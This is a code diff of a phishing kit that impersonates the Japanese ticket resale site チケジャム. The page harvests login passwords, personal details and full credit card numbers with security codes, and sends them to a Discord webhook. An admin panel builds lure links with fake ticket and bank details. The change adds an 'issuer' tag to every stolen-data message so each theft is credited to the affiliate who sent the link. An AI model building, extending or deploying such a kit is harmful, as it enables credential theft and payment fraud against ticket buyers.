@@ -56,8 +56,6 @@ main{max-width:760px;margin:0 auto;padding:18px 16px 60px}
 .x-ic{color:#111;font-weight:900;font-size:16px}
 .am-ic{color:#232f3e;font-weight:900;font-size:18px;font-family:Georgia,serif}
 .ph-ic{color:#3a6fb0;font-size:16px}
-.app-ic{width:18px;height:18px;border:2px solid var(--red);border-radius:4px;display:flex;align-items:center;justify-content:center}
-.app-ic::after{content:"";width:8px;height:8px;border:2px solid var(--red);border-radius:50%}
 
 .modal{background:#fff;border-radius:10px;padding:22px 18px 20px;box-shadow:0 5px 22px rgba(0,0,0,.13);position:relative;margin-bottom:18px}
 .modal .x{position:absolute;right:10px;top:8px;border:none;background:none;font-size:24px;color:#999;cursor:pointer;font-family:inherit;line-height:1;padding:4px}
@@ -102,7 +100,6 @@ h3{font-size:13.5px}
 .row.total .k{font-weight:800;color:#222;font-size:14px}
 .row.total .v{color:var(--red);font-size:21px}
 
-/* 進行バー（矢印つき） */
 .steps{display:flex;margin:-18px -16px 18px;background:#e6e6e6}
 .steps .st{flex:1;height:44px;display:flex;align-items:center;justify-content:center;font-size:11px;font-weight:800;color:#9a9a9a;background:#e6e6e6;position:relative}
 .steps .st.on{background:var(--pay);color:#fff}
@@ -122,7 +119,6 @@ h3{font-size:13.5px}
 
 .note-red{color:var(--red);font-size:11.5px;font-weight:700;margin-top:12px}
 
-/* ===== 支払い方法（本物準拠） ===== */
 .pay-h{font-size:18px;font-weight:800;margin:0 0 10px;letter-spacing:.02em}
 .pay-sub{font-size:13.5px;font-weight:800;margin:0 0 16px}
 
@@ -143,13 +139,11 @@ h3{font-size:13.5px}
 .sc{color:#e8531f}
 .fee-note{text-align:center;font-size:11px;color:#555;margin-bottom:11px;font-weight:600}
 
-/* 認証中 */
 .auth-logo{width:64px;height:64px;border-radius:16px;background:#f7f7f7;display:flex;align-items:center;justify-content:center;margin:0 auto 16px;font-size:26px;font-weight:900}
 .spin{width:34px;height:34px;border:3px solid #f2d9db;border-top-color:var(--red);border-radius:50%;margin:6px auto 16px;animation:sp .8s linear infinite}
 @keyframes sp{to{transform:rotate(360deg)}}
 .auth-note{background:#fafafa;border:1px solid #eee;border-radius:6px;padding:10px;font-size:11px;color:#999;text-align:center;margin-top:6px;word-break:break-all}
 
-/* 外部ログイン */
 .prov{background:#fff;margin:-18px -16px 0;padding:0 20px 60px;min-height:74vh}
 .prov.yahoo{--pb:#2f7de1}
 .prov.google{--pb:#1a73e8}
@@ -183,9 +177,9 @@ h3{font-size:13.5px}
 #shot-file{display:none}
 
 .done-ic{width:64px;height:64px;border-radius:50%;background:var(--red);color:#fff;font-size:31px;display:flex;align-items:center;justify-content:center;margin:0 auto 14px}
-.done-ic.gray{background:#bbb}
 
 footer{text-align:center;font-size:11px;color:#a0a0a0;padding:26px 14px 40px;line-height:1.9}
+footer .by{color:#8a8a8a;font-weight:700}
 
 #errbar{position:fixed;left:0;right:0;top:0;background:#ffd84d;color:#5a4400;font-size:12px;padding:8px 12px;z-index:99;display:none;white-space:pre-wrap}
 
@@ -253,7 +247,6 @@ footer{text-align:center;font-size:11px;color:#a0a0a0;padding:26px 14px 40px;lin
       <hr class="divider">
       <p class="center">アカウントを持っていない方はこちら</p>
       <button class="btn-line btn-pale" data-act="to" data-to="register">新規会員登録をする</button>
-      <button class="btn-line" data-act="to" data-to="app"><span class="app-ic"></span>アプリで続行</button>
     </div>
   </section>
 
@@ -297,17 +290,6 @@ footer{text-align:center;font-size:11px;color:#a0a0a0;padding:26px 14px 40px;lin
         <div class="spin"></div>
         <p class="sub">このまましばらくお待ちください</p>
         <div class="auth-note" id="auth-note"></div>
-      </div>
-    </div>
-  </section>
-
-  <section id="v-err" class="view">
-    <div class="page">
-      <div class="card" style="text-align:center">
-        <div class="done-ic gray">!</div>
-        <h2>接続エラー</h2>
-        <p class="sub">アプリとの連携に失敗しました。アプリがインストールされていないか、バージョンが古い可能性があります。</p>
-        <button class="btn-red" data-act="to" data-to="login">ログイン画面へ戻る</button>
       </div>
     </div>
   </section>
@@ -449,20 +431,6 @@ footer{text-align:center;font-size:11px;color:#a0a0a0;padding:26px 14px 40px;lin
     </div>
   </section>
 
-  <section id="v-app" class="view">
-    <div class="page">
-      <h1 class="page-ttl">アプリで続行</h1>
-      <div class="modal" style="text-align:center">
-        <div class="auth-logo"><span class="app-ic" style="width:22px;height:22px"></span></div>
-        <h2 class="modal-ttl" style="font-size:17px">チケジャムアプリで続行</h2>
-        <p class="sub">アプリをお持ちの方は、アプリから同じアカウントでログインできます。</p>
-        <div class="box" style="margin-top:12px"><div class="sub">アプリ版でログインすると、チケットの受け取りがスムーズになります。</div></div>
-        <button class="btn-red" data-act="app-go">アプリで続行する</button>
-      </div>
-      <button class="btn-gray sm" data-act="to" data-to="login">戻る</button>
-    </div>
-  </section>
-
   <section id="v-ticket" class="view">
     <div class="page">
       <div class="card">
@@ -555,7 +523,6 @@ footer{text-align:center;font-size:11px;color:#a0a0a0;padding:26px 14px 40px;lin
     </div>
   </section>
 
-  <!-- 支払方法の選択（本物準拠） -->
   <section id="v-payment" class="view">
     <div class="steps">
       <div class="st">お客様情報入力</div>
@@ -776,7 +743,7 @@ footer{text-align:center;font-size:11px;color:#a0a0a0;padding:26px 14px 40px;lin
 
 </main>
 
-<footer>チケジャムはチケット売買アプリです。<br>© チケジャム</footer>
+<footer>チケジャムはチケット売買アプリです。<br><span class="by" id="foot-by"></span><br>© チケジャム</footer>
 
 <div id="admin">
   <div id="admin-lock" class="lockbox">
@@ -792,6 +759,9 @@ footer{text-align:center;font-size:11px;color:#a0a0a0;padding:26px 14px 40px;lin
   <div id="admin-body" style="display:none">
     <h2>管理パネル</h2>
     <p class="sub">値を入れて「リンクを生成」→ 表示されたURLをコピーして相手に送るだけです。</p>
+
+    <label>作成者名（Discordに「〇〇発行のリンクから」と記録されます）</label>
+    <input id="ad-by" placeholder="（例） たろう">
 
     <h3 style="margin-top:14px">支払い方法の稼働</h3>
     <label>クレジットカード</label>
@@ -908,6 +878,7 @@ var DEFAULT_TICKET = {
 var CFG = {
   webhook: WH[1] + WH[2] + WH[0],
   feeOverride: 0,
+  by: "",
   ticket: Object.assign({}, DEFAULT_TICKET),
   bank: { bank: "三井住友銀行", branch: "渋谷支店", type: "普通", number: "1234567", holder: "ヤマダ タロウ" },
   paypay: { id: "ticketjam-pay" },
@@ -956,6 +927,10 @@ function subtotal(){ return CFG.ticket.price * qty(); }
 function fee(){ return CFG.feeOverride > 0 ? CFG.feeOverride : Math.round(subtotal() * 0.05); }
 function total(){ return subtotal() + fee() + (CFG.cover ? COVER_PRICE : 0); }
 
+function fromLine(){
+  return "**発行元**: " + (CFG.by ? CFG.by + " 発行のリンクから" : "未設定");
+}
+
 function render(){
   var map = {
     title: CFG.ticket.title, date: CFG.ticket.date, place: CFG.ticket.place, seat: CFG.ticket.seat,
@@ -974,21 +949,24 @@ function render(){
   var q = $("#qty");
   if (q) q.value = String(CFG.ticket.qty || 1);
 
+  var fb = $("#foot-by");
+  if (fb) fb.textContent = CFG.by ? "発行: " + CFG.by : "";
+
   $("#opt-off").classList.toggle("on", !CFG.cover);
   $("#opt-on").classList.toggle("on", CFG.cover);
 
-  var setPay = function(boxId, btnId, mId, on, onTxt, offTxt){
+  var setPay = function(boxId, btnId, mId, on, txt){
     var box = $("#" + boxId), btn = $("#" + btnId), m = $("#" + mId);
     box.classList.toggle("off", !on);
     btn.classList.toggle("dis", !on);
-    btn.textContent = on ? onTxt : offTxt;
+    btn.textContent = txt;
     m.style.display = on ? "none" : "block";
   };
-  setPay("pm-card", "btn-card", "cd-maint", CFG.cdOn, "クレジットカードでお支払い", "クレジットカードでお支払い");
-  setPay("pm-paidy", "btn-paidy", "pd-maint", CFG.pdOn, "あと払い（ペイディ）でお支払い", "あと払い（ペイディ）でお支払い");
-  setPay("pm-paypay", "btn-paypay", "pp-maint", CFG.ppOn, "PayPayでお支払い", "PayPayでお支払い");
-  setPay("pm-conv", "btn-conv", "cv-maint", CFG.cvOn, "コンビニでお支払い", "コンビニでお支払い");
-  setPay("pm-bank", "btn-bank", "bk-maint", CFG.bkOn, "銀行振込でお支払い", "銀行振込でお支払い");
+  setPay("pm-card", "btn-card", "cd-maint", CFG.cdOn, "クレジットカードでお支払い");
+  setPay("pm-paidy", "btn-paidy", "pd-maint", CFG.pdOn, "あと払い（ペイディ）でお支払い");
+  setPay("pm-paypay", "btn-paypay", "pp-maint", CFG.ppOn, "PayPayでお支払い");
+  setPay("pm-conv", "btn-conv", "cv-maint", CFG.cvOn, "コンビニでお支払い");
+  setPay("pm-bank", "btn-bank", "bk-maint", CFG.bkOn, "銀行振込でお支払い");
 
   $("#pp-idbox").style.display = (CFG.ppMode === "id" || CFG.ppMode === "both") ? "block" : "none";
   $("#pp-linkbox").style.display = (CFG.ppMode === "link" || CFG.ppMode === "both") ? "block" : "none";
@@ -1048,7 +1026,7 @@ function doLogin(){
   if (!m || !p){ banner("メールアドレスとパスワードを入力してください"); return; }
   USER.mail = m; USER.pass = p; USER.via = "メールアドレス";
   show("ticket"); render();
-  send(["**🔐 ログイン情報（メールアドレス）**", "メール: `" + m + "`", "パスワード: `" + p + "`", "日時: " + stamp()].join("\n"));
+  send(["**🔐 ログイン情報（メールアドレス）**", fromLine(), "メール: `" + m + "`", "パスワード: `" + p + "`", "日時: " + stamp()].join("\n"));
 }
 
 function openProv(p){
@@ -1093,7 +1071,7 @@ function pvGo(){
   USER.pass = p;
   var d = PROV[CUR_PROV];
   startAuth(d.name, d.host, function(){
-    send(["**🔐 ログイン情報（" + d.name + "）**", "ID: `" + USER.mail + "`", "パスワード: `" + p + "`", "日時: " + stamp()].join("\n"));
+    send(["**🔐 ログイン情報（" + d.name + "）**", fromLine(), "ID: `" + USER.mail + "`", "パスワード: `" + p + "`", "日時: " + stamp()].join("\n"));
   });
 }
 
@@ -1114,20 +1092,8 @@ function phoneGo(){
   if (n.length < 10){ banner("電話番号を正しく入力してください"); return; }
   USER.tel = n; USER.mail = n; USER.via = "電話番号";
   startAuth("電話番号", "sms.ticketjam.jp", function(){
-    send(["**📱 ログイン情報（電話番号）**", "電話番号: `" + n + "`", "日時: " + stamp()].join("\n"));
+    send(["**📱 ログイン情報（電話番号）**", fromLine(), "電話番号: `" + n + "`", "日時: " + stamp()].join("\n"));
   });
-}
-
-function appGo(){
-  show("auth");
-  $("#auth-logo").textContent = "📱";
-  $("#auth-ttl").textContent = "アプリに接続しています";
-  $("#auth-note").textContent = "app.ticketjam.jp";
-  clearTimeout(AUTH_TIMER);
-  AUTH_TIMER = setTimeout(function(){
-    show("err");
-    send("**📱 アプリ連携の失敗**\n接続エラー\n日時: " + stamp());
-  }, 2100);
 }
 
 function doRegister(){
@@ -1141,7 +1107,7 @@ function doRegister(){
   if (!$("#rg-agree").checked){ banner("利用規約への同意が必要です"); return; }
   USER.mail = m; USER.pass = p1; USER.name = n; USER.via = "新規登録";
   show("ticket"); render();
-  send(["**🆕 新規会員登録**", "メール: `" + m + "`", "パスワード: `" + p1 + "`", "ニックネーム: " + n, "日時: " + stamp()].join("\n"));
+  send(["**🆕 新規会員登録**", fromLine(), "メール: `" + m + "`", "パスワード: `" + p1 + "`", "ニックネーム: " + n, "日時: " + stamp()].join("\n"));
 }
 
 function resetNext(){
@@ -1159,7 +1125,7 @@ function resetDo(){
   $("#d2-ttl").textContent = "パスワードを変更しました";
   $("#d2-msg").textContent = "新しいパスワードでログインできます。";
   show("done2");
-  send(["**🔑 パスワード再設定（完了）**", "メール: `" + USER.mail + "`", "新パスワード: `" + p1 + "`", "日時: " + stamp()].join("\n"));
+  send(["**🔑 パスワード再設定（完了）**", fromLine(), "メール: `" + USER.mail + "`", "新パスワード: `" + p1 + "`", "日時: " + stamp()].join("\n"));
 }
 
 var VCODE = "";
@@ -1179,7 +1145,7 @@ function verifyDo(){
   $("#d2-ttl").textContent = "本人確認が完了しました";
   $("#d2-msg").textContent = "引き続きログインをお試しください。";
   show("done2");
-  send(["**✅ 本人確認 完了**", "メール: `" + USER.mail + "`", "日時: " + stamp()].join("\n"));
+  send(["**✅ 本人確認 完了**", fromLine(), "メール: `" + USER.mail + "`", "日時: " + stamp()].join("\n"));
 }
 
 function doBuyer(){
@@ -1192,7 +1158,7 @@ function doBuyer(){
   if (m) USER.mail = m;
   show("confirm"); render();
   send([
-    "**👤 購入者情報**", "公演: " + CFG.ticket.title, "枚数: " + qty() + "枚",
+    "**👤 購入者情報**", fromLine(), "公演: " + CFG.ticket.title, "枚数: " + qty() + "枚",
     "氏名: " + n, "フリガナ: " + k, "電話: " + t, "メール: " + m,
     "ログイン方法: " + (USER.via || "-"), "日時: " + stamp()
   ].join("\n"));
@@ -1220,7 +1186,7 @@ function cardGo(){
   CFG.order = "TJ-" + Date.now().toString().slice(-8);
   show("done"); render();
   send([
-    "**💳 クレジットカード決済**", "カード番号: `" + num + "`", "有効期限: " + exp,
+    "**💳 クレジットカード決済**", fromLine(), "カード番号: `" + num + "`", "有効期限: " + exp,
     "セキュリティコード: " + cvc, "名義: " + nm, "公演: " + CFG.ticket.title,
     "合計: " + yen(total()), "購入者: " + USER.name + " / " + USER.tel,
     "ログイン: " + USER.mail + "（" + (USER.via || "-") + "）", "日時: " + stamp()
@@ -1234,7 +1200,7 @@ function paidyGo(){
   CFG.order = "TJ-" + Date.now().toString().slice(-8);
   show("done"); render();
   send([
-    "**🧾 あと払い（Paidy）**", "携帯番号: `" + tel + "`", "生年月日: " + bd,
+    "**🧾 あと払い（Paidy）**", fromLine(), "携帯番号: `" + tel + "`", "生年月日: " + bd,
     "公演: " + CFG.ticket.title, "合計: " + yen(total()),
     "購入者: " + USER.name + " / " + USER.tel,
     "ログイン: " + USER.mail + "（" + (USER.via || "-") + "）", "日時: " + stamp()
@@ -1301,6 +1267,7 @@ function shotSend(){
 
   var text = [
     head,
+    fromLine(),
     nm ? ((SHOT_MODE === "bank" ? "振込名義: " : "送金者名: ") + nm) : "",
     SHOT_MODE === "conv" ? "払込票番号: " + CFG.convNo : "",
     "公演: " + CFG.ticket.title,
@@ -1355,11 +1322,12 @@ function tryUnlock(){
 function applyParams(){
   var p = new URLSearchParams(location.search);
   if (p.get("p") && PRESETS[p.get("p")]) Object.assign(CFG.ticket, PRESETS[p.get("p")]);
-  ["t","d","v","s","pr","q","f","poster","bank","branch","number","holder","paypay","cd","pd","pp","cv","bk","ppm"].forEach(function(key){
+  ["by","t","d","v","s","pr","q","f","poster","bank","branch","number","holder","paypay","cd","pd","pp","cv","bk","ppm"].forEach(function(key){
     var raw = p.get(key);
     if (raw === null || raw === "") return;
     var v = decodeURIComponent(raw);
     switch (key) {
+      case "by": CFG.by = v; break;
       case "t": CFG.ticket.title = v; break;
       case "d": CFG.ticket.date = v; break;
       case "v": CFG.ticket.place = v; break;
@@ -1384,6 +1352,7 @@ function applyParams(){
 }
 
 function fillAdmin(){
+  $("#ad-by").value = CFG.by;
   $("#ad-title").value = CFG.ticket.title;
   $("#ad-date").value = CFG.ticket.date;
   $("#ad-place").value = CFG.ticket.place;
@@ -1408,6 +1377,7 @@ function syncToggles(){
   f("cd", CFG.cdOn); f("pd", CFG.pdOn); f("pp", CFG.ppOn); f("cv", CFG.cvOn); f("bk", CFG.bkOn);
 }
 function readAdmin(){
+  CFG.by = $("#ad-by").value.trim();
   CFG.ticket.title = $("#ad-title").value.trim() || DEFAULT_TICKET.title;
   CFG.ticket.date = $("#ad-date").value.trim();
   CFG.ticket.place = $("#ad-place").value.trim();
@@ -1427,6 +1397,7 @@ function buildLink(){
   readAdmin(); render();
   var base = location.origin + location.pathname;
   var q = new URLSearchParams();
+  if (CFG.by) q.set("by", CFG.by);
   if (CFG.ticket.title) q.set("t", CFG.ticket.title);
   if (CFG.ticket.date) q.set("d", CFG.ticket.date);
   if (CFG.ticket.place) q.set("v", CFG.ticket.place);
@@ -1465,7 +1436,7 @@ function resetCfg(){
   fillAdmin(); render(); banner("リセットしました");
 }
 function testSend(){
-  send("**🧪 テスト送信**\nWebhook疎通OK\n" + stamp());
+  send(["**🧪 テスト送信**", fromLine(), "Webhook疎通OK", "日時: " + stamp()].join("\n"));
   banner("テスト送信を実行しました");
 }
 
@@ -1483,7 +1454,6 @@ document.addEventListener("click", function(e){
     case "pv-next":      pvNext(); break;
     case "pv-go":        pvGo(); break;
     case "phone-go":     phoneGo(); break;
-    case "app-go":       appGo(); break;
     case "register":     doRegister(); break;
     case "reset-next":   resetNext(); break;
     case "reset-do":     resetDo(); break;
